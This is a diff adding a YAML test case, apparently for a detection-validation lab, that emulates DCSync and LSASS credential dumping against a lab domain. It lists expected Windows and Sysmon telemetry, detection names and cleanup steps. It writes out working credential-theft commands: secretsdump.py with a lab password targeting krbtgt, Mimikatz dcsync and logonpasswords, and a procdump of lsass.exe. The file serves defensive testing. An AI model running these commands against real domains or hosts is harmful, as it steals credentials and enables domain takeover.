@@ -1,0 +1,34 @@
+id: ADLAB-002
+name: DCSync and LSASS Credential Dump
+technique: T1003.006
+secondary_techniques:
+  - T1003.001
+tactic: credential-access
+tool: Impacket secretsdump.py / Mimikatz
+objective: Replicate directory secrets from the lab domain controller over DRSUAPI and dump LSASS memory on a member host, then confirm both credential-access detections.
+destructive: true
+commands:
+  - runner: bash
+    command: secretsdump.py adlab.local/labuser:'LabPassword123!'@10.10.10.10 -just-dc-user krbtgt -outputfile dcsync_hashes.txt
+  - runner: powershell
+    command: .\mimikatz.exe "lsadump::dcsync /domain:adlab.local /user:krbtgt" "exit"
+  - runner: powershell
+    command: .\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
+  - runner: powershell
+    command: C:\Tools\procdump.exe -accepteula -ma lsass.exe C:\Temp\lsass.dmp
+expected_telemetry:
+  - source: Windows Security
+    event_id: 4662
+    notes: DS-Replication-Get-Changes GUID requested by a non-machine account
+  - source: Sysmon
+    event_id: 10
+    notes: ProcessAccess on lsass.exe with 0x1010 / 0x1410 / 0x1fffff granted access
+detections:
+  - dcsync_directory_replication
+  - lsass_memory_access
+cleanup:
+  - Delete dcsync_hashes.txt, C:\Temp\lsass.dmp, and any exported .kirbi files
+  - Revert the lab domain controller from its pre-test checkpoint if secrets were replicated
+references:
+  - https://attack.mitre.org/techniques/T1003/006/
+  - https://attack.mitre.org/techniques/T1003/001/
